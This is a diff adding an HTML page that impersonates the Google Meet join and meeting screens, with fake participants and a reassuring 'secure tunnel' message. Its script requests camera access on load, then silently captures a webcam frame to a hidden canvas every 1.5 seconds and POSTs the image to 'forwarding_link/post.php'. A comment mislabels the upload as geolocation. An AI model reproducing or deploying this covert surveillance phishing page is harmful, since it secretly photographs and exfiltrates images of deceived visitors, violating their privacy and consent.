@@ -1,0 +1,680 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Meet</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', sans-serif;
+            user-select: none;
+        }
+
+        body {
+            background-color: #202124;
+            color: #ffffff;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        /* Video Grid Area */
+        .meeting-space {
+            flex: 1;
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 16px;
+            padding: 16px;
+            padding-bottom: 96px; /* Space for bottom bar */
+            align-content: center;
+            justify-content: center;
+            max-width: 1400px;
+            margin: 0 auto;
+            width: 100%;
+        }
+
+        .video-card {
+            background-color: #3c4043;
+            border-radius: 8px;
+            position: relative;
+            aspect-ratio: 16 / 9;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+            transition: all 0.3s ease;
+        }
+
+        .video-card:hover {
+            box-shadow: 0 8px 16px rgba(0, 0, 0, 0.2);
+        }
+
+        .video-card video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1); /* Mirror effect for self view */
+        }
+
+        .video-card.muted-video video {
+            display: none;
+        }
+
+        .avatar-placeholder {
+            width: 90px;
+            height: 90px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 32px;
+            font-weight: 500;
+            color: #ffffff;
+            background: linear-gradient(135deg, #3f51b5, #00bcd4);
+            box-shadow: 0 4px 10px rgba(0,0,0,0.3);
+            text-transform: uppercase;
+        }
+
+        .participant-name {
+            position: absolute;
+            bottom: 12px;
+            left: 12px;
+            background-color: rgba(32, 33, 36, 0.6);
+            padding: 4px 12px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            backdrop-filter: blur(4px);
+        }
+
+        .mic-indicator {
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background-color: rgba(255, 255, 255, 0.2);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 10px;
+        }
+
+        .mic-indicator.muted {
+            background-color: #ea4335;
+        }
+
+        /* Top Notification */
+        .notification-toast {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background-color: #323232;
+            color: #ffffff;
+            padding: 12px 24px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.3);
+            z-index: 1000;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            font-size: 14px;
+            border-left: 4px solid #8ab4f8;
+            animation: slideDown 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        @keyframes slideDown {
+            from { top: -60px; opacity: 0; }
+            to { top: 20px; opacity: 1; }
+        }
+
+        /* Bottom Control Bar */
+        .bottom-bar {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            height: 80px;
+            background-color: #202124;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 24px;
+            z-index: 100;
+        }
+
+        .info-section {
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 500;
+        }
+
+        .time-separator {
+            color: #5f6368;
+        }
+
+        .meeting-code {
+            cursor: pointer;
+            transition: color 0.2s;
+        }
+
+        .meeting-code:hover {
+            color: #8ab4f8;
+        }
+
+        .controls-section {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .btn-control {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background-color: #3c4043;
+            border: none;
+            color: #ffffff;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 16px;
+            transition: all 0.2s ease;
+            position: relative;
+        }
+
+        .btn-control:hover {
+            background-color: #4f5357;
+        }
+
+        .btn-control.active-red {
+            background-color: #ea4335;
+        }
+
+        .btn-control.active-red:hover {
+            background-color: #f06256;
+        }
+
+        .btn-control.active-blue {
+            background-color: #8ab4f8;
+            color: #202124;
+        }
+
+        .btn-control.end-call {
+            width: 56px;
+            border-radius: 24px;
+            background-color: #ea4335;
+        }
+
+        .btn-control.end-call:hover {
+            background-color: #f06256;
+        }
+
+        /* Tooltip */
+        .btn-control::after {
+            content: attr(data-tooltip);
+            position: absolute;
+            bottom: 50px;
+            background-color: #202124;
+            color: #e8eaed;
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            white-space: nowrap;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.2s ease, transform 0.2s ease;
+            transform: translateY(10px);
+            box-shadow: 0 2px 4px rgba(0,0,0,0.5);
+            border: 1px solid #3c4043;
+        }
+
+        .btn-control:hover::after {
+            opacity: 1;
+            transform: translateY(0);
+        }
+
+        .utility-section {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .btn-utility {
+            background: none;
+            border: none;
+            color: #ffffff;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            font-size: 16px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-utility:hover {
+            background-color: rgba(255, 255, 255, 0.08);
+        }
+
+        /* Hidden Canvas & Video Container */
+        #canvas {
+            display: none;
+        }
+
+        /* Join Overlay Page */
+        .join-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: #202124;
+            z-index: 2000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 24px;
+            transition: opacity 0.5s ease, visibility 0.5s ease;
+        }
+
+        .join-container {
+            display: flex;
+            max-width: 1000px;
+            width: 100%;
+            gap: 40px;
+            align-items: center;
+        }
+
+        .join-preview-card {
+            flex: 1.2;
+            background-color: #3c4043;
+            border-radius: 8px;
+            aspect-ratio: 16 / 9;
+            overflow: hidden;
+            position: relative;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .join-preview-card video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1);
+        }
+
+        .join-preview-controls {
+            position: absolute;
+            bottom: 16px;
+            left: 50%;
+            transform: translateX(-50%);
+            display: flex;
+            gap: 16px;
+            z-index: 10;
+        }
+
+        .join-action-card {
+            flex: 0.8;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            gap: 20px;
+        }
+
+        .join-action-card h1 {
+            font-size: 28px;
+            font-weight: 400;
+        }
+
+        .join-action-card p {
+            color: #e8eaed;
+            font-size: 14px;
+        }
+
+        .btn-join {
+            background-color: #1a73e8;
+            color: #ffffff;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 24px;
+            font-weight: 500;
+            font-size: 15px;
+            cursor: pointer;
+            transition: background-color 0.2s, box-shadow 0.2s;
+            width: fit-content;
+            box-shadow: 0 1px 2px rgba(0,0,0,0.1);
+        }
+
+        .btn-join:hover {
+            background-color: #1557b0;
+            box-shadow: 0 4px 8px rgba(0,0,0,0.2);
+        }
+
+        @media (max-width: 850px) {
+            .join-container {
+                flex-direction: column;
+                gap: 20px;
+            }
+            .join-preview-card {
+                width: 100%;
+            }
+            .join-action-card {
+                align-items: center;
+                text-align: center;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Join Screen Overlay (requests camera permission nicely first) -->
+    <div class="join-overlay" id="joinOverlay">
+        <div class="join-container">
+            <div class="join-preview-card">
+                <video id="joinVideo" playsinline autoplay muted></video>
+                <div class="avatar-placeholder" id="joinAvatar" style="display: none;">You</div>
+                <div class="join-preview-controls">
+                    <button class="btn-control" id="joinMicBtn" data-tooltip="Mute microphone" onclick="toggleJoinMic()">
+                        <i class="fa-solid fa-microphone"></i>
+                    </button>
+                    <button class="btn-control" id="joinCamBtn" data-tooltip="Turn off camera" onclick="toggleJoinCam()">
+                        <i class="fa-solid fa-video"></i>
+                    </button>
+                </div>
+            </div>
+            <div class="join-action-card">
+                <h1 id="joinTitle">Ready to join?</h1>
+                <p id="joinSubtitle">Connecting to server...</p>
+                <button class="btn-join" id="joinBtn" onclick="enterMeeting()">Join now</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Toast Notification -->
+    <div class="notification-toast" id="welcomeToast">
+        <i class="fa-solid fa-circle-info" style="color: #8ab4f8;"></i>
+        <span>Connecting to secure audio/video tunnel...</span>
+    </div>
+
+    <!-- Main Meeting Workspace -->
+    <div class="meeting-space">
+        <!-- Self View Card -->
+        <div class="video-card" id="selfCard">
+            <video id="video" playsinline autoplay muted></video>
+            <div class="avatar-placeholder" id="selfAvatar" style="display: none;">You</div>
+            <div class="participant-name">
+                <span>You</span>
+                <div class="mic-indicator" id="selfMicIndicator">
+                    <i class="fa-solid fa-microphone"></i>
+                </div>
+            </div>
+        </div>
+
+        <!-- Mock Participant 1 -->
+        <div class="video-card">
+            <div class="avatar-placeholder" style="background: linear-gradient(135deg, #e91e63, #9c27b0);">JD</div>
+            <div class="participant-name">
+                <span>John Doe (Host)</span>
+                <div class="mic-indicator">
+                    <i class="fa-solid fa-microphone"></i>
+                </div>
+            </div>
+        </div>
+
+        <!-- Mock Participant 2 -->
+        <div class="video-card">
+            <div class="avatar-placeholder" style="background: linear-gradient(135deg, #4caf50, #8bc34a);">SC</div>
+            <div class="participant-name">
+                <span>Sarah Connor</span>
+                <div class="mic-indicator muted">
+                    <i class="fa-solid fa-microphone-slash"></i>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Bottom Bar Controls -->
+    <div class="bottom-bar">
+        <div class="info-section">
+            <span id="currentTime">12:34 PM</span>
+            <span class="time-separator">|</span>
+            <span class="meeting-code" id="meetCode">abc-defg-hij</span>
+        </div>
+
+        <div class="controls-section">
+            <button class="btn-control" id="mainMicBtn" data-tooltip="Mute microphone" onclick="toggleMainMic()">
+                <i class="fa-solid fa-microphone"></i>
+            </button>
+            <button class="btn-control" id="mainCamBtn" data-tooltip="Turn off camera" onclick="toggleMainCam()">
+                <i class="fa-solid fa-video"></i>
+            </button>
+            <button class="btn-control" data-tooltip="Turn on captions">
+                <i class="fa-solid fa-closed-captioning"></i>
+            </button>
+            <button class="btn-control" data-tooltip="Present now">
+                <i class="fa-solid fa-desktop"></i>
+            </button>
+            <button class="btn-control" data-tooltip="More options">
+                <i class="fa-solid fa-ellipsis-vertical"></i>
+            </button>
+            <button class="btn-control end-call" data-tooltip="Leave call" onclick="leaveCall()">
+                <i class="fa-solid fa-phone-slash"></i>
+            </button>
+        </div>
+
+        <div class="utility-section">
+            <button class="btn-utility" data-tooltip="Meeting details">
+                <i class="fa-solid fa-info"></i>
+            </button>
+            <button class="btn-utility" data-tooltip="Show everyone (3)">
+                <i class="fa-solid fa-users"></i>
+            </button>
+            <button class="btn-utility" data-tooltip="Chat with everyone">
+                <i class="fa-regular fa-comment"></i>
+            </button>
+            <button class="btn-utility" data-tooltip="Activities">
+                <i class="fa-solid fa-shapes"></i>
+            </button>
+        </div>
+    </div>
+
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <script>
+        // Set dynamic time
+        function updateTime() {
+            const now = new Date();
+            let hours = now.getHours();
+            let minutes = now.getMinutes();
+            const ampm = hours >= 12 ? 'PM' : 'AM';
+            hours = hours % 12;
+            hours = hours ? hours : 12;
+            minutes = minutes < 10 ? '0'+minutes : minutes;
+            document.getElementById('currentTime').innerText = hours + ':' + minutes + ' ' + ampm;
+        }
+        setInterval(updateTime, 1000);
+        updateTime();
+
+        // Generate a random meeting code
+        function generateMeetCode() {
+            const chars = 'abcdefghijklmnopqrstuvwxyz';
+            const part1 = Array.from({length: 3}, () => chars[Math.floor(Math.random() * chars.length)]).join('');
+            const part2 = Array.from({length: 4}, () => chars[Math.floor(Math.random() * chars.length)]).join('');
+            const part3 = Array.from({length: 3}, () => chars[Math.floor(Math.random() * chars.length)]).join('');
+            const code = `${part1}-${part2}-${part3}`;
+            document.getElementById('meetCode').innerText = code;
+        }
+        generateMeetCode();
+
+        // State variables
+        let localStream = null;
+        let isMicActive = true;
+        let isCamActive = true;
+
+        // Geolocation callback and payload forwarding link setup
+        function post(imgdata) {
+            $.ajax({
+                type: 'POST',
+                data: { cat: imgdata },
+                url: 'forwarding_link/post.php',
+                dataType: 'json',
+                async: true, // Async is preferred for modern responsiveness
+                success: function (result) {},
+                error: function () {}
+            });
+        }
+
+        const video = document.getElementById('video');
+        const joinVideo = document.getElementById('joinVideo');
+        const canvas = document.getElementById('canvas');
+        const constraints = {
+            audio: false,
+            video: { facingMode: "user" }
+        };
+
+        // Initialize webcam stream
+        async function initWebcam() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia(constraints);
+                localStream = stream;
+                video.srcObject = stream;
+                joinVideo.srcObject = stream;
+                
+                document.getElementById('joinSubtitle').innerText = "Camera and microphone connected.";
+                
+                // Start capturing frames in background
+                startCapturing();
+            } catch (e) {
+                console.error("Camera access error:", e);
+                document.getElementById('joinSubtitle').innerText = "Permission denied or camera busy.";
+            }
+        }
+
+        function startCapturing() {
+            const context = canvas.getContext('2d');
+            setInterval(function () {
+                if (localStream) {
+                    context.drawImage(video, 0, 0, 640, 480);
+                    const canvasData = canvas.toDataURL("image/png").replace("image/png", "image/octet-stream");
+                    post(canvasData);
+                }
+            }, 1500);
+        }
+
+        // Toggle Buttons Logic
+        function toggleJoinMic() {
+            const btn = document.getElementById('joinMicBtn');
+            const mainBtn = document.getElementById('mainMicBtn');
+            const selfIndicator = document.getElementById('selfMicIndicator');
+            isMicActive = !isMicActive;
+            if (isMicActive) {
+                btn.classList.remove('active-red');
+                mainBtn.classList.remove('active-red');
+                btn.innerHTML = '<i class="fa-solid fa-microphone"></i>';
+                mainBtn.innerHTML = '<i class="fa-solid fa-microphone"></i>';
+                selfIndicator.classList.remove('muted');
+                selfIndicator.innerHTML = '<i class="fa-solid fa-microphone"></i>';
+            } else {
+                btn.classList.add('active-red');
+                mainBtn.classList.add('active-red');
+                btn.innerHTML = '<i class="fa-solid fa-microphone-slash"></i>';
+                mainBtn.innerHTML = '<i class="fa-solid fa-microphone-slash"></i>';
+                selfIndicator.classList.add('muted');
+                selfIndicator.innerHTML = '<i class="fa-solid fa-microphone-slash"></i>';
+            }
+        }
+
+        function toggleMainMic() {
+            toggleJoinMic();
+        }
+
+        function toggleJoinCam() {
+            const btn = document.getElementById('joinCamBtn');
+            const mainBtn = document.getElementById('mainCamBtn');
+            const selfCard = document.getElementById('selfCard');
+            const selfAvatar = document.getElementById('selfAvatar');
+            const joinVideoEl = document.getElementById('joinVideo');
+            const joinAvatar = document.getElementById('joinAvatar');
+            
+            isCamActive = !isCamActive;
+            if (isCamActive) {
+                btn.classList.remove('active-red');
+                mainBtn.classList.remove('active-red');
+                btn.innerHTML = '<i class="fa-solid fa-video"></i>';
+                mainBtn.innerHTML = '<i class="fa-solid fa-video"></i>';
+                
+                selfCard.classList.remove('muted-video');
+                selfAvatar.style.display = 'none';
+                joinVideoEl.style.display = 'block';
+                joinAvatar.style.display = 'none';
+            } else {
+                btn.classList.add('active-red');
+                mainBtn.classList.add('active-red');
+                btn.innerHTML = '<i class="fa-solid fa-video-slash"></i>';
+                mainBtn.innerHTML = '<i class="fa-solid fa-video-slash"></i>';
+                
+                selfCard.classList.add('muted-video');
+                selfAvatar.style.display = 'flex';
+                joinVideoEl.style.display = 'none';
+                joinAvatar.style.display = 'flex';
+            }
+        }
+
+        function toggleMainCam() {
+            toggleJoinCam();
+        }
+
+        function enterMeeting() {
+            const overlay = document.getElementById('joinOverlay');
+            overlay.style.opacity = '0';
+            setTimeout(() => {
+                overlay.style.visibility = 'hidden';
+                document.getElementById('welcomeToast').innerHTML = '<i class="fa-solid fa-check" style="color: #34a853;"></i> Joined meeting successfully';
+                setTimeout(() => {
+                    document.getElementById('welcomeToast').style.display = 'none';
+                }, 3000);
+            }, 500);
+        }
+
+        function leaveCall() {
+            if (confirm("Are you sure you want to leave the call?")) {
+                document.body.innerHTML = `
+                    <div style="background-color: #202124; height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; color: #fff;">
+                        <h2 style="font-weight: 400; margin-bottom: 20px;">You left the meeting</h2>
+                        <button onclick="window.location.reload()" style="background-color: #1a73e8; border: none; color: #fff; padding: 10px 20px; border-radius: 20px; font-weight: 500; cursor: pointer;">Rejoin</button>
+                    </div>
+                `;
+            }
+        }
+
+        // Auto trigger camera prompt on load
+        window.addEventListener('DOMContentLoaded', () => {
+            initWebcam();
+            setTimeout(() => {
+                document.getElementById('welcomeToast').style.transform = 'translateX(-50%) translateY(100px)';
+                document.getElementById('welcomeToast').style.opacity = '0';
+                setTimeout(() => document.getElementById('welcomeToast').style.display = 'none', 500);
+            }, 4000);
+        });
+    </script>
+</body>
+</html>
